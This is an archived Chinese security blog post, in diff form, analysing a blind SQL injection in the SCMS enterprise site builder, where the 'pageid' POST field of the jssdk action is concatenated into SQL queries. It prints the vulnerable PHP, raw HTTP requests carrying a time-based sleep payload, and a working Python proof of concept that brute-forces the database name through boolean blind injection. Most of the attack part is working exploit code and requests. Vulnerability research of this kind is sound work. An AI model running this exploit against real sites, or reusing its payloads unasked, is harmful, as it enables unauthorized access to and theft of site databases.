@@ -1,0 +1,255 @@
+---
+title: Scms Blind Injection | Y4er
+author: Y4er
+blog_name: Y4er's Blog
+blog_url: https://y4er.com/
+source_url: https://y4er.com/posts/scms-blind-injection
+published_at: '2019-07-16'
+archived_at: '2026-12-29'
+category: 05-code-audit
+tags:
+- 代码审计
+summary: 闲着无聊，看到cnvd上昨天爆出来一个scms的注入，今天分析一下。
+license: 版权归原作者所有
+content_hash: sha256:7cb7e11718e4f1f27a88c1ff8151c2ca3cc121c5fcc5de1180fb696fff885e01
+---
+
+> **原文标题**：Scms Blind Injection | Y4er
+> **作者 / 博客**：Y4er（[Y4er's Blog](https://y4er.com/)）
+> **原文链接**：<https://y4er.com/posts/scms-blind-injection>
+> **发布日期**：2019-07-16 ｜ **归档日期**：2026-12-29
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+[← 全部文章](/posts/)
+
+[代码审计](/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)
+
+# Scms Blind Injection
+
+闲着无聊，看到cnvd上昨天爆出来一个scms的注入，今天分析一下。
+
+Y4er2019年7月16日3 分钟阅读
+
+[#代码审计](/tags/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)
+
+文章目录
+
+[scms企业建站系统存在盲注](#scms企业建站系统存在盲注)
+
+## scms企业建站系统存在盲注
+
+闲着无聊，看到cnvd上昨天爆出来一个scms的注入，今天分析一下。
+
+E:\code\php\scms\js\scms.php:173
+
+```php
+case "jssdk":
+    $APPID = $C_wx_appid;
+    $APPSECRET = $C_wx_appsecret;
+    $info = getbody("https://api.weixin.qq.com/cgi-bin/token?grant_type=client_credential&appid=" . $APPID . "&secret=" . $APPSECRET, "");
+    $access_token = json_decode($info)->access_token;
+    $info = getbody("https://api.weixin.qq.com/cgi-bin/ticket/getticket?access_token=" . $access_token . "&type=jsapi", "");
+    $ticket = json_decode($info)->ticket;
+    $url = $_POST["url"];
+    $noncestr = gen_key(20);
+    $timestamp = time();
+    $pageid = $_POST["pageid"];
+    if ($pageid == "") {
+        $pageid = 1;
+    }
+    switch ($_POST["pagetype"]) {
+        case "index":
+            $img = $C_ico;
+            break;
+        case "text":
+            $img = getrs("select * from " . TABLE . "text where T_id=" . $pageid, "T_pic");
+            break;
+        case "product":
+            $img = getrs("select * from " . TABLE . "psort where S_id=" . $pageid, "S_pic");
+            break;
+        case "productinfo":
+            $img = splitx(getrs("select * from " . TABLE . "product where P_id=" . $pageid, "P_path"), "__", 0);
+            break;
+        case "news":
+            $img = getrs("select * from " . TABLE . "nsort where S_id=" . $pageid, "S_pic");
+            break;
+        case "newsinfo":
+            $img = getrs("select * from " . TABLE . "news where N_id=" . $pageid, "N_pic");
+            break;
+        case "form":
+            $img = getrs("select * from " . TABLE . "form where F_id=" . $pageid, "F_pic");
+            break;
+        case "contact":
+            $img = $C_ico;
+            break;
+        case "guestbook":
+            $img = $C_ico;
+            break;
+    }
+
+    $sign = sha1("jsapi_ticket=" . $ticket . "&noncestr=" . $noncestr . "&timestamp=" . $timestamp . "&url=" . $url);
+
+    echo "{\"nonceStr\":\"" . $noncestr . "\",\"timestamp\":\"" . $timestamp . "\",\"signature\":\"" . $sign . "\",\"appid\":\"" . $APPID . "\",\"img\":\"http://" . $_SERVER["HTTP_HOST"] . $C_dir . $img . "\",\"ticket\":\"" . $ticket . "\"}";
+
+    break;
+```
+
+可以看到`$pageid = $_POST["pageid"];`直接从POST中赋值，并且直接拼接到sql语句中。
+
+过滤了一些东西，在这我给出一个payload
+
+首先先判断pageid是否存在
+
+```php
+POST /js/scms.php?action=jssdk HTTP/1.1
+Host: php.local
+Content-Length: 30
+Pragma: no-cache
+Cache-Control: no-cache
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/75.0.3770.100 Safari/537.36
+Origin: http://php.local
+Content-Type: application/x-www-form-urlencoded
+DNT: 1
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3
+Referer: http://php.local/js/scms.php?action=jssdk
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Cookie: Ov1T_2132_saltkey=WKW5M101; Ov1T_2132_lastvisit=1562845214; PHPSESSID=erjg0os8p6mcdbjm7ug5b3qn34; XDEBUG_SESSION=PHPSTORM
+Connection: close
+
+pagetype=productinfo&pageid=78
+```
+
+如果存在返回包应该是包含了img字段并且有具体的图片地址，例如
+
+```json
+{"nonceStr":"merxK0Nu9iDC89zy4hGa","timestamp":"1563254507","signature":"5a8ed288f82d8292c5372636a57c43461dac8104","appid":"wxXXXXXXXXXX","img":"http://php.local/media/20151019120842158.jpg","ticket":""}
+```
+
+如果你的pageid是不存在的话，你的sleep时间将会是5的倍数
+
+可以参考admintony师傅的文章[MySQL的逻辑运算符(and_or_xor)的工作机制研究](https://www.t00ls.net/articles-45590.html)
+
+给出payload
+
+```http
+POST /js/scms.php?action=jssdk HTTP/1.1
+Host: php.local
+Content-Length: 89
+Pragma: no-cache
+Cache-Control: no-cache
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/75.0.3770.100 Safari/537.36
+Origin: http://php.local
+Content-Type: application/x-www-form-urlencoded
+DNT: 1
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3
+Referer: http://php.local/js/scms.php?action=jssdk
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Cookie: Ov1T_2132_saltkey=WKW5M101; Ov1T_2132_lastvisit=1562845214; PHPSESSID=erjg0os8p6mcdbjm7ug5b3qn34; XDEBUG_SESSION=PHPSTORM
+Connection: close
+
+pagetype=productinfo&pageid=78 %26%26 if(ascii(substring(database(),1,1))=115,sleep(5),1)
+```
+
+值得一提的是scms过滤了一系列关键字比如`select` `update` `'` `/*` `\`，那么具体的payload就靠大家发挥了
+
+在这提供一个poc
+
+```python
+POC代码如下：
+import requests
+import urllib.parse
+
+chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz_0123456789'
+
+url='http://local/js/scms.php'
+
+def getDatabaseLength():
+    print('开始爆破数据库长度。。。')
+    for i in range(10):
+        payload="1%0Aand%0Aif(length(database())>{},1,0)#".format(i)
+        payload=urllib.parse.unquote(payload)
+        data = {
+            'action':'jssdk',
+            'pagetype':'text',
+            'pageid':payload
+        }
+        # print(data)
+        # data = urllib.parse.unquote(data)
+        # print(data)
+        rs = requests.post(url=url,data=data)
+        rs.encode='utf-8'
+        # print(rs.text)
+        if "20151019102732946.jpg" not in rs.text:
+            print("数据库名的长度为：{}".format(i))
+            return i
+
+def getDatabaseName():
+    print('开始获取数据库名')
+    databasename = ''
+
+    length = getDatabaseLength()
+    # length = 4
+    for i in range(1,length+1):
+        for c in chars:
+            payload='1%0Aand%0Aif(ascii(substr(database(),{},1))={},1,0)#'.format(i,ord(c))
+            # print(payload)
+            payload = urllib.parse.unquote(payload)
+            data = {
+                'action': 'jssdk',
+                'pagetype': 'text',
+                'pageid': payload
+            }
+            rs = requests.post(url=url, data=data)
+            rs.encode = 'utf-8'
+            # print(rs.text)
+            if "20151019102732946.jpg" in rs.text:
+                databasename = databasename+c
+                print(databasename)
+
+    return databasename
+getDatabaseName()
+```
+
+[← 上一篇**渗透测试中弹shell的多种方式及bypass**](/posts/reverse-shell-bypass/)
+
+[下一篇 →**Discuz Ml v3.x 代码执行分析**](/posts/discuz-ml-exec-code/)
+
+Continue reading
+
+## 相关文章
+
+[代码审计](/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)2021年10月20日3 分钟阅读
+
+## [CVE-2021-22941 Citrix ShareFile Storage RCE](/posts/citrix-sharefile-cve-2021-22941-rce/)
+
+前言 刷推特看到的，分析一下。Citrix的账号直接注册登录就行，可以下载试用。安装就不说了，server2016+iis+.netFramework48。
+
+[#CVE](/tags/CVE/)[#Citrix ShareFile](/tags/Citrix%20ShareFile/)[#.NET](/tags/.NET/)[#代码审计](/tags/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)
+
+[→](/posts/citrix-sharefile-cve-2021-22941-rce/)
+
+[代码审计](/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)2020年3月9日4 分钟阅读
+
+## [Weblogic CVE-2020-2555 反序列化RCE EXP构造](/posts/weblogic-cve-2020-2555/)
+
+2020.03.06 早上4点，看到了清水川崎师傅推送了Weblogic CVE-2020-2555的通告，在推特上搜了一波，发现有详细的分析文章，遂有此文。
+
+[#反序列化](/tags/%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/)[#Java](/tags/Java/)[#代码审计](/tags/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)
+
+[→](/posts/weblogic-cve-2020-2555/)
+
+[代码审计](/categories/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)2019年12月10日6 分钟阅读
+
+## [Weiphp5 未授权访问](/posts/weiphp5-unauthorized/)
+
+这是islogin()的定义，从session中取，0-未登录，大于0-当前登录用户ID。未登录时!islogin()为真。
+
+[#代码审计](/tags/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/)
+
+[→](/posts/weiphp5-unauthorized/)
